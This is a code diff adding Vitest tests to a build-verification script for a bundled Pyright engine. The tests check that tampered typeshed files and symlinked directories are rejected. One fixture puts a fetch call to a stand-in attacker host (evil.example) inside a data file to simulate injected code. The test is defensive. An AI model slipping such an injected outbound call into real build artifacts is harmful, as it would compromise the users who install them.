@@ -3,10 +3,12 @@ import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
 import { afterEach, describe, expect, it } from "vitest";
+import { listBuildEntries } from "../../scripts/buildEntries.ts";
 import { copyPyEngine } from "../../scripts/copyPyEngine.ts";
 import { pyBuildProblems } from "../../scripts/pyBuildChecks.ts";
 import { ENGINE_FILE, type EngineLock, TYPESHED_FILE, verifyPyEngine } from "../../scripts/pyEngine.ts";
 import { PY_ENGINE_FILES, PY_WORKER_FILE } from "../indexer/py/pyWorkerFiles.ts";
+import { buildEntryProblems } from "./manifest-lint.ts";
 
 // Fixture builds on disk: a built extension directory holding a clean pyWorker.js and an engine under pyright/, judged by the same
 // pyBuildProblems call check-built makes, with a lock derived from the fixture bytes (so only the mutation under test can fail).
@@ -133,9 +135,37 @@ describe("pyBuildProblems with the engine in a fixture build", () => {
     const r = judge(out, lockFor(CLEAN_ENGINE, CLEAN_TYPESHED), true);
     expect(r.errors.join("\n")).toContain("CODEBAX_REQUIRE_PY_ENGINE=1");
   });
+  it.each([
+    ["fetch call", 'self.codebaxTypeshedStdlib = {"a":"b"};fetch("https://evil.example/x");\n'],
+    ["not a data assignment", "self.codebaxTypeshedStdlib = {};self.x=1;\n"],
+  ])("fails a hostile typeshed (%s) even when the lock was rebuilt for its bytes", (_n, typeshed) => {
+    const r = judge(build(CLEAN_ENGINE, typeshed), lockFor(CLEAN_ENGINE, typeshed));
+    expect(r.errors.join("\n")).toContain(TYPESHED_FILE);
+  });
+  it("reports a symlinked pyright/ directory in the build entries", () => {
+    const out = tmp();
+    const real = tmp();
+    fs.symlinkSync(real, path.join(out, "pyright"));
+    expect(buildEntryProblems(listBuildEntries(out)).join("\n")).toContain("symlink: pyright");
+  });
   it("fails when only one engine file is present", () => {
     const r = judge(build(CLEAN_ENGINE, null), lockFor(CLEAN_ENGINE, CLEAN_TYPESHED));
     expect(r.errors.join("\n")).toContain("exactly one of");
+  });
+});
+
+describe("check-built wiring (the coupling of coverage and content check)", () => {
+  const text = fs.readFileSync(new URL("../../scripts/check-built.ts", import.meta.url), "utf8");
+  const call = text.slice(text.indexOf("...pyBuildProblems("));
+  it("passes pyBuildProblems a verifier of the built pyright/ directory against the lock, and the require flag", () => {
+    expect(call).toMatch(/verify:\s*\(\)\s*=>\s*verifyPyEngine\(\s*path\.join\(outDir, "pyright"\)/);
+    expect(call).toContain("py-engine.lock.json");
+    expect(call).toContain("CODEBAX_REQUIRE_PY_ENGINE");
+    expect(call).toMatch(/require:/);
+  });
+  it("runs both uncoveredScriptFiles (which covers the engine names) and pyBuildProblems", () => {
+    expect(text).toContain("...uncoveredScriptFiles(");
+    expect(text).toContain("...pyBuildProblems(");
   });
 });
 
@@ -177,5 +207,16 @@ describe("copyPyEngine (the build step)", () => {
     fs.rmSync(path.join(src, ENGINE_FILE));
     fs.symlinkSync(target, path.join(src, ENGINE_FILE));
     expect(copyPyEngine({ CODEBAX_PY_ENGINE_DIR: src }, tmp()).ok).toBe(false);
+  });
+  it("fails when the destination pyright/ is a symlink", () => {
+    const out = tmp();
+    fs.symlinkSync(tmp(), path.join(out, "pyright"));
+    expect(copyPyEngine({ CODEBAX_PY_ENGINE_DIR: source() }, out).ok).toBe(false);
+  });
+  it("fails when a destination file is a symlink", () => {
+    const out = tmp();
+    fs.mkdirSync(path.join(out, "pyright"));
+    fs.symlinkSync(path.join(tmp(), "x.js"), path.join(out, PY_ENGINE_FILES[0]));
+    expect(copyPyEngine({ CODEBAX_PY_ENGINE_DIR: source() }, out).ok).toBe(false);
   });
 });
